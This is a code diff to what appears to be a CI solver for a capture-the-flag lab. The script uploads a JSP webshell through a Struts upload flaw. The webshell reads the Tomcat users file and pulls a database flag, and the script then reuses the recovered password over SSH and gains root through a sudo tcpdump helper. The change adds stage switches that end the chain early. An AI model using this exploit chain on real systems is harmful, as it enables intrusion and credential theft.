@@ -17,6 +17,9 @@ SSH_PORT = os.environ.get("STRUTTED_SSH_PORT", "10022")
 ROOT = Path(__file__).resolve().parents[3]
 FLAGS = json.loads((ROOT / "labs/strutted/flags/releases/1.0.0.json").read_text(encoding="utf-8"))["flags"]
 PROBE = "/strutted-full-chain-probe.jsp"
+STAGE = os.environ.get("STRUTTED_STAGE", "root")
+if STAGE not in {"web", "user", "root"}:
+    raise SystemExit("STRUTTED_STAGE must be web, user or root")
 
 
 def http(path: str, data: bytes | None = None, headers: dict[str, str] | None = None) -> str:
@@ -57,13 +60,17 @@ def ssh(command: str, password: str) -> str:
 
 
 def upload_probe() -> str:
+    credential_probe = (
+        'out.print(Files.readString(Paths.get("/etc/tomcat9/tomcat-users.xml")));'
+        if STAGE in {"user", "root"} else ""
+    )
     jsp = (
         '<%@ page contentType="text/plain" %>'
         '<%@ page import="java.nio.file.*" %>'
         '<%@ page import="java.sql.*" %>'
         '<% out.print("STRUTTED_USER=" + System.getProperty("user.name") + "|");'
-        'out.print(Files.readString(Paths.get("/etc/tomcat9/tomcat-users.xml")));'
-        'try(Connection c=DriverManager.getConnection("jdbc:sqlite:/var/lib/strutted/data/url_mappings.db");'
+        + credential_probe
+        + 'try(Connection c=DriverManager.getConnection("jdbc:sqlite:/var/lib/strutted/data/url_mappings.db");'
         'PreparedStatement p=c.prepareStatement("SELECT CONFIG_VALUE FROM APP_CONFIG WHERE CONFIG_KEY = \'web_flag\'");'
         'ResultSet r=p.executeQuery()){if(r.next())out.print("|WEB_FLAG=" + r.getString(1));} %>'
     ).encode()
@@ -99,6 +106,10 @@ def upload_probe() -> str:
     if FLAGS["web"] not in last:
         raise AssertionError("Uploaded JSP did not retrieve the exact Web Flag from the real SQLite APP_CONFIG")
 
+    if STAGE == "web":
+        print("PASS: public HTTP -> genuine Struts upload flaw -> tomcat execution -> exact Web Flag")
+        return None
+
     match = re.search(r'<user username="admin" password="([^"]+)"', last)
     if not match:
         raise AssertionError("Tomcat configuration exposed through the Web foothold did not contain the documented sample credential")
@@ -113,11 +124,18 @@ def main() -> None:
     if not Path("/usr/bin/sshpass").exists():
         raise SystemExit("sshpass is required by the CI player client")
     password = upload_probe()
+    if STAGE == "web":
+        print("STRUTTED_WEB_STAGE=PASS")
+        return
 
     identity_and_user = ssh("id -un && cat /home/james/user.txt", password).splitlines()
     if identity_and_user != ["james", FLAGS["user"]]:
         raise AssertionError("Recovered Tomcat configuration credential did not yield james and the exact User Flag")
-    print("PASS: Web foothold -> Tomcat configuration credential reuse -> SSH james -> exact User Flag")
+    print("PASS: Web Flag + SSH james + exact User Flag")
+
+    if STAGE == "user":
+        print("STRUTTED_USER_STAGE=PASS")
+        return
 
     helper = (
         "#!/bin/sh\n"
@@ -148,7 +166,7 @@ def main() -> None:
         raise AssertionError("Real tcpdump post-rotation helper did not run as root and retrieve the exact Root Flag")
     ssh("rm -f /home/james/.ttp-strutted-root-helper.sh /home/james/.ttp-strutted-root-proof", password)
     print("PASS: SSH james -> real sudo tcpdump post-rotation helper -> UID 0 -> exact Root Flag")
-    print("STRUTTED_CONTINUOUS_PLAYER_FULL_CHAIN=PASS")
+    print("STRUTTED_ROOT_STAGE=PASS (Web + User + Root Flags)")
 
 
 if __name__ == "__main__":
